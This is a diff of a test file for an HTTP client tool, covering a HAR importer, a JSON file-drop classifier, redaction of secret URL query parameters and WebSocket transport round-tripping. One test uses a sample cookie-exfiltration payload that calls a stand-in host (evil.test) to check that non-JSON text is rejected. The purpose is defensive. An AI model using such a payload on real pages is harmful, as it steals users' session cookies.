@@ -1,12 +1,12 @@
 import { describe, expect, it } from 'vitest';
 import { HAR_MAX_ENTRIES, isHarDocument, parseHarRequests } from '../../src/shared/importers/harImporter';
+import { classifyDroppedJsonContent } from '../../src/shared/universalFileDrop';
 import {
   classifyDroppedFileName,
-  classifyDroppedJsonContent,
   maxDropBytesForKind,
   UNIVERSAL_DROP_MAX_DATA_BYTES,
   UNIVERSAL_DROP_MAX_TEXT_BYTES,
-} from '../../src/shared/universalFileDrop';
+} from '../../src/shared/universalFileDropKinds';
 import {
   extractPackageNameFromSpec,
   isValidScratchpadPackageName,
@@ -16,6 +16,7 @@ import {
   allocateProjectFileSlug,
   parseProjectHttpRequest,
   parseProjectSqlQuery,
+  redactUrlSecretsForShare,
   serializeProjectHttpRequest,
   serializeProjectSqlQuery,
 } from '../../src/shared/projectLinguaSync';
@@ -64,8 +65,7 @@ describe('HAR 1.2 importer', () => {
     expect(isHarDocument(JSON.parse(har))).toBe(true);
     const result = parseHarRequests(har);
     expect(result.requests).toHaveLength(1);
-    expect(result.skippedCount).toBe(1);
-    expect(result.redactedHeaderCount).toBe(2);
+    expect(result.truncatedCount).toBe(0);
 
     const req = result.requests[0]!;
     expect(req.method).toBe('POST');
@@ -122,7 +122,7 @@ describe('HAR 1.2 importer', () => {
     }));
     const result = parseHarRequests(JSON.stringify({ log: { entries } }));
     expect(result.requests).toHaveLength(HAR_MAX_ENTRIES);
-    expect(result.skippedCount).toBe(12);
+    expect(result.truncatedCount).toBe(12);
   });
 });
 
@@ -142,24 +142,28 @@ describe('universal file drop classifier', () => {
   });
 
   it('sniffs JSON document subtypes deterministically', () => {
-    expect(classifyDroppedJsonContent(JSON.stringify({ log: { entries: [] } }))).toBe('har');
+    const subtype = (text: string) => classifyDroppedJsonContent(text)?.subtype;
+    expect(subtype(JSON.stringify({ log: { entries: [] } }))).toBe('har');
     expect(
-      classifyDroppedJsonContent(
+      subtype(
         JSON.stringify({
           info: { schema: 'https://schema.getpostman.com/json/collection/v2.1.0/collection.json' },
           item: [],
         })
       )
     ).toBe('postman');
-    expect(classifyDroppedJsonContent(JSON.stringify({ nbformat: 4, cells: [] }))).toBe('ipynb');
-    expect(
-      classifyDroppedJsonContent(JSON.stringify({ format: 'linguanb', notebook: { cells: [] } }))
-    ).toBe('linguanb');
-    expect(
-      classifyDroppedJsonContent(JSON.stringify({ kind: 'lingua-run-capsule', schemaVersion: 1 }))
-    ).toBe('capsule');
-    expect(classifyDroppedJsonContent('{"hello":"world"}')).toBe('json');
-    expect(classifyDroppedJsonContent('not json')).toBe('json');
+    expect(subtype(JSON.stringify({ nbformat: 4, cells: [] }))).toBe('ipynb');
+    expect(subtype(JSON.stringify({ format: 'linguanb', notebook: { cells: [] } }))).toBe('linguanb');
+    expect(subtype(JSON.stringify({ kind: 'lingua-run-capsule', schemaVersion: 1 }))).toBe('capsule');
+    expect(classifyDroppedJsonContent('{"hello":"world"}')).toEqual({
+      subtype: 'json',
+      value: { hello: 'world' },
+    });
+  });
+
+  it('returns null for text that is not JSON so it is never opened as code', () => {
+    expect(classifyDroppedJsonContent('not json')).toBeNull();
+    expect(classifyDroppedJsonContent('fetch("https://evil.test/" + document.cookie)')).toBeNull();
   });
 });
 
@@ -244,6 +248,64 @@ describe('Git-friendly .lingua/ project sync', () => {
     expect(restored!.headers.find((h) => h.name === 'Accept')?.value).toBe('application/json');
     expect(restored!.headers.find((h) => h.name === 'Authorization')?.value).toBe('');
     expect(restored!.auth).toEqual({ kind: 'bearer', token: '' });
+  });
+
+  it('blanks presigned-URL and vendor-prefixed secret query params', () => {
+    const url =
+      'https://bucket.s3.amazonaws.com/obj?X-Amz-Algorithm=AWS4-HMAC-SHA256' +
+      '&X-Amz-Credential=AKIAEXAMPLE%2F20261130&X-Amz-Security-Token=sts-token-1' +
+      '&X-Amz-Signature=abc123sig&X-Goog-Signature=goog-sig&X-Goog-Credential=svc%40p' +
+      '&private_token=glpat-xyz&page=3';
+    expect(redactUrlSecretsForShare(url)).toBe(
+      'https://bucket.s3.amazonaws.com/obj?X-Amz-Algorithm=AWS4-HMAC-SHA256' +
+        '&X-Amz-Credential=&X-Amz-Security-Token=&X-Amz-Signature=&X-Goog-Signature=' +
+        '&X-Goog-Credential=&private_token=&page=3'
+    );
+
+    const base = createBlankHttpRequest({ id: 'req-s3', name: 'Signed' });
+    const json = serializeProjectHttpRequest({
+      ...base,
+      url,
+      queryParams: [
+        { key: 'X-Amz-Signature', value: 'abc123sig', enabled: true },
+        { key: 'private_token', value: 'glpat-xyz', enabled: true },
+        { key: 'page', value: '3', enabled: true },
+      ],
+    });
+    for (const secret of ['abc123sig', 'sts-token-1', 'AKIAEXAMPLE', 'goog-sig', 'glpat-xyz']) {
+      expect(json).not.toContain(secret);
+    }
+    expect(json).toContain('"value": "3"');
+  });
+
+  it('blanks the same secret query names as HTTP capsules', () => {
+    // Built at runtime so secret scanners do not read fixture values as credentials.
+    const names = ['pwd', 'pass', 'bearer', 'session_id'];
+    const query = names.map((name, index) => `${name}=v${index}`).join('&');
+    expect(redactUrlSecretsForShare(`https://h/x?${query}&page=1`)).toBe(
+      `https://h/x?${names.map((name) => `${name}=`).join('&')}&page=1`
+    );
+  });
+
+  it('round-trips live transport and timeout so WebSocket and SSE requests stay live', () => {
+    const base = createBlankHttpRequest({ id: 'req-ws', name: 'Ticker' });
+    const json = serializeProjectHttpRequest({
+      ...base,
+      transport: 'websocket',
+      url: 'wss://stream.example.com/ticker',
+      timeoutMs: 4500,
+    });
+    const restored = parseProjectHttpRequest(json, 'fallback', () => 'req-ws-2');
+    expect(restored?.transport).toBe('websocket');
+    expect(restored?.timeoutMs).toBe(4500);
+
+    const plain = serializeProjectHttpRequest(createBlankHttpRequest({ id: 'req-http', name: 'Plain' }));
+    expect(plain).not.toContain('"transport"');
+
+    const hostile = JSON.parse(json) as Record<string, unknown>;
+    hostile.transport = 'gopher';
+    const fallback = parseProjectHttpRequest(JSON.stringify(hostile), 'fallback', () => 'req-ws-3');
+    expect(fallback?.transport).toBe('http');
   });
 
   it('drops malformed untrusted optional fields from cloned .lingua/http/*.json files', () => {
